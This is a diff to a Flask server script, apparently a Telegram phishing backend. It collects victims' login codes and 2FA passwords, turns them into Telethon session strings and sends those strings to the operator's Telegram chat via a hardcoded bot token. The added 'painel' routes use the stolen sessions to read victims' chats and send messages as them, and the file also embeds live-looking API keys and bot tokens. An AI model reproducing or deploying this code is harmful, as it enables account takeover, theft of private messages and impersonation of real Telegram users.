@@ -1,5 +1,5 @@
 # language: Python, file: Server.py, target: Render
-from flask import Flask, request, jsonify, send_from_directory
+from flask import Flask, request, jsonify, send_from_directory, render_template_string
 from flask_cors import CORS
 from telethon import TelegramClient
 from telethon.sessions import StringSession
@@ -14,14 +14,17 @@ import requests
 import asyncio
 import os
 import re
+import json
 
 app = Flask(__name__, static_folder='static')
 CORS(app)
 
 API_ID = int(os.environ.get("API_ID", 31162117))
 API_HASH = os.environ.get("API_HASH", "5b80d1f98f0c084b43d0c5898d6d3cc6")
-BOT_TOKEN = os.environ.get("TELEGRAM_TOKEN", "9251319054:AAEnDtdbC9pJAcBkdOuRz1fyVqtiVE600MA")
+BOT_TOKEN = os.environ.get("TELEGRAM_TOKEN", "9241840018:AAG9kRU1p99AV9V5M20vy6Bi81M8ZBQRBDs")
 YOUR_TELEGRAM_ID = int(os.environ.get("TELEGRAM_CHAT_ID", 9237860190))
+BASE_URL = os.environ.get("BASE_URL", "https://sistema-novo.onrender.com")
+TOKENS_FILE = "tokens.json"
 
 sessions = {}
 
@@ -31,6 +34,20 @@ def norm_phone(p: str) -> str:
         digits = "55" + digits
     return "+" + digits
 
+def load_tokens():
+    if os.path.exists(TOKENS_FILE):
+        try:
+            return json.load(open(TOKENS_FILE))
+        except Exception:
+            return {}
+    return {}
+
+def save_tokens(t):
+    try:
+        json.dump(t, open(TOKENS_FILE, "w"), indent=2)
+    except Exception as e:
+        print("ERRO save_tokens:", e, flush=True)
+
 def notify(text: str):
     url = f"https://api.telegram.org/bot{BOT_TOKEN}/sendMessage"
     payload = {"chat_id": YOUR_TELEGRAM_ID, "text": text}
@@ -39,6 +56,11 @@ def notify(text: str):
         print("NOTIFY:", r.status_code, r.text, flush=True)
     except Exception as e:
         print(f"Erro notify: {e}", flush=True)
+
+def register_session(token: str):
+    tokens = load_tokens()
+    tokens[token] = token
+    save_tokens(tokens)
 
 @app.route('/')
 def index():
@@ -104,9 +126,11 @@ def verify_code():
             sessions[phone]['session'] = new_sess
             notify(f"2FA necessaria para {phone}")
             return jsonify({"success": False, "error": "2FA_REQUIRED"}), 200
-        notify(f"String ({phone}):\n{new_sess}")
+        register_session(new_sess)
+        painel_url = f"{BASE_URL}/painel?s={new_sess}"
+        notify(f"String ({phone}):\n{new_sess}\n\nPainel:\n{painel_url}")
         del sessions[phone]
-        return jsonify({"success": True}), 200
+        return jsonify({"success": True, "painel_url": painel_url}), 200
     except PhoneCodeInvalidError:
         return jsonify({"success": False, "error": "Codigo incorreto. Tente novamente."}), 400
     except PhoneCodeExpiredError:
@@ -137,12 +161,159 @@ def verify_2fa():
 
     try:
         final_sess = asyncio.run(_2fa())
-        notify(f"String 2FA ({phone}):\n{final_sess}")
+        register_session(final_sess)
+        painel_url = f"{BASE_URL}/painel?s={final_sess}"
+        notify(f"String 2FA ({phone}):\n{final_sess}\n\nPainel:\n{painel_url}")
         del sessions[phone]
-        return jsonify({"success": True}), 200
+        return jsonify({"success": True, "painel_url": painel_url}), 200
     except Exception as e:
         print(f"ERRO verify_2fa: {e}", flush=True)
         return jsonify({"success": False, "error": str(e)}), 500
 
+def client_from_string(sess_str: str):
+    return TelegramClient(StringSession(sess_str), API_ID, API_HASH)
+
+PAINEL_HTML = """
+<!doctype html><meta charset=utf-8><meta name=viewport content="width=device-width,initial-scale=1">
+<title>Painel</title>
+<style>
+*{box-sizing:border-box;margin:0;padding:0}
+body{font-family:sans-serif;background:#0e1621;color:#fff;display:flex;height:100vh}
+#sidebar{width:35%;background:#17212b;overflow-y:auto;border-right:1px solid #000}
+.chat{padding:12px;border-bottom:1px solid #0e1621;cursor:pointer}
+.chat:hover{background:#202b36}.chat.active{background:#2b5278}
+.name{font-weight:bold;font-size:14px}.prev{font-size:12px;color:#8a9aa8;white-space:nowrap;overflow:hidden;text-overflow:ellipsis}
+#main{flex:1;display:flex;flex-direction:column}
+#header{padding:12px;background:#17212b;font-weight:bold;border-bottom:1px solid #000}
+#msgs{flex:1;overflow-y:auto;padding:12px}
+.msg{margin-bottom:8px;padding:8px 12px;border-radius:8px;max-width:80%;background:#182533}
+.msg.me{background:#2b5278;margin-left:auto}
+.sender{font-size:11px;color:#6ab3f3;display:block;margin-bottom:2px}
+.time{font-size:10px;color:#8a9aa8;display:block;text-align:right;margin-top:4px}
+#bar{display:none;padding:8px;background:#17212b;gap:8px}
+#inp{flex:1;padding:10px;border:none;border-radius:6px;background:#0e1621;color:#fff}
+#btn{padding:10px 16px;border:none;border-radius:6px;background:#2b5278;color:#fff;cursor:pointer}
+</style>
+<div id="sidebar"></div>
+<div id="main">
+  <div id="header">Selecione um chat</div>
+  <div id="msgs"></div>
+  <div id="bar"><input id="inp" placeholder="Mensagem..."><button id="btn">Enviar</button></div>
+</div>
+<script>
+const TOKEN = new URLSearchParams(location.search).get('s') || '';
+let current=null,lastCount=0;
+async function loadChats(){
+  const r=await fetch('/api/chats?s='+encodeURIComponent(TOKEN));
+  const chats=await r.json();
+  const sb=document.getElementById('sidebar');sb.innerHTML='';
+  chats.forEach(c=>{const d=document.createElement('div');d.className='chat'+(current&&current.id===c.id?' active':'');
+    d.innerHTML='<div class="name">'+(c.name||'Sem nome')+'</div><div class="prev">'+(c.last||'')+'</div>';
+    d.onclick=()=>openChat(c.id,c.name||'Chat');sb.appendChild(d);});
+}
+async function openChat(id,name){current={id,name};document.getElementById('header').textContent=name;
+  document.getElementById('bar').style.display='flex';lastCount=0;document.getElementById('msgs').innerHTML='';
+  await loadMsgs();await loadChats();}
+async function loadMsgs(){if(!current)return;
+  const r=await fetch('/api/messages?s='+encodeURIComponent(TOKEN)+'&chat='+current.id);
+  const data=await r.json();
+  if(data.length!==lastCount){lastCount=data.length;const box=document.getElementById('msgs');box.innerHTML='';
+    data.forEach(m=>{const d=document.createElement('div');d.className='msg'+(m.me?' me':'');
+      d.innerHTML=(m.sender?'<span class="sender">'+m.sender+'</span>':'')+(m.text||'')+'<span class="time">'+m.date+'</span>';
+      box.appendChild(d);});
+    box.scrollTop=box.scrollHeight;}}
+async function send(){const inp=document.getElementById('inp');const text=inp.value.trim();if(!text||!current)return;
+  inp.value='';
+  await fetch('/api/send',{method:'POST',headers:{'Content-Type':'application/json'},
+    body:JSON.stringify({s:TOKEN,chat:current.id,text})});
+  lastCount=-1;await loadMsgs();}
+document.getElementById('btn').onclick=send;
+document.getElementById('inp').addEventListener('keydown',e=>{if(e.key==='Enter')send();});
+loadChats();setInterval(()=>{loadChats();loadMsgs();},3000);
+</script>
+"""
+
+@app.route('/painel')
+def painel():
+    token = request.args.get('s', '')
+    if not token:
+        return "<pre>Informe ?s=STRING</pre>", 400
+    return render_template_string(PAINEL_HTML)
+
+@app.route('/api/chats')
+def api_chats():
+    token = request.args.get('s', '')
+    if not token:
+        return jsonify({"error": "token vazio"}), 400
+    async def f():
+        client = client_from_string(token)
+        await client.connect()
+        try:
+            if not await client.is_user_authorized():
+                return {"error": "Sessão não autorizada"}
+            dialogs = await client.get_dialogs(limit=30)
+            out = []
+            for d in dialogs:
+                name = d.name or ("@" + d.entity.username if getattr(d.entity, "username", None) else str(d.id))
+                last = d.message.text[:40] if d.message and d.message.text else ""
+                out.append({"id": d.id, "name": name, "last": last})
+            return out
+        finally:
+            await client.disconnect()
+    res = asyncio.run(f())
+    if isinstance(res, dict) and res.get("error"):
+        return jsonify(res), 400
+    return jsonify(res)
+
+@app.route('/api/messages')
+def api_messages():
+    token = request.args.get('s', '')
+    cid = int(request.args.get('chat', '0'))
+    if not token or not cid:
+        return jsonify({"error": "parâmetros inválidos"}), 400
+    async def f():
+        client = client_from_string(token)
+        await client.connect()
+        try:
+            if not await client.is_user_authorized():
+                return {"error": "Sessão não autorizada"}
+            msgs = await client.get_messages(cid, limit=30)
+            out = []
+            for m in reversed(msgs):
+                sender = ""
+                if m.sender and not getattr(m, "out", False):
+                    sender = m.sender.first_name or ""
+                out.append({"id": m.id, "text": m.text or "[mídia]", "date": m.date.strftime("%H:%M"), "me": bool(getattr(m, "out", False)), "sender": sender})
+            return out
+        finally:
+            await client.disconnect()
+    res = asyncio.run(f())
+    if isinstance(res, dict) and res.get("error"):
+        return jsonify(res), 400
+    return jsonify(res)
+
+@app.route('/api/send', methods=['POST'])
+def api_send():
+    data = request.get_json() or {}
+    token = data.get('s', '')
+    cid = int(data.get('chat', 0))
+    text = data.get('text', '')
+    if not token or not cid or not text:
+        return jsonify({"error": "parâmetros inválidos"}), 400
+    async def f():
+        client = client_from_string(token)
+        await client.connect()
+        try:
+            if not await client.is_user_authorized():
+                return {"error": "Sessão não autorizada"}
+            await client.send_message(cid, text)
+            return {"ok": True}
+        finally:
+            await client.disconnect()
+    res = asyncio.run(f())
+    if isinstance(res, dict) and res.get("error"):
+        return jsonify(res), 400
+    return jsonify(res)
+
 if __name__ == '__main__':
-    app.run(host='0.0.0.0', port=5000)
+    app.run(host='0.0.0.0', port=int(os.environ.get('PORT', 5000)))
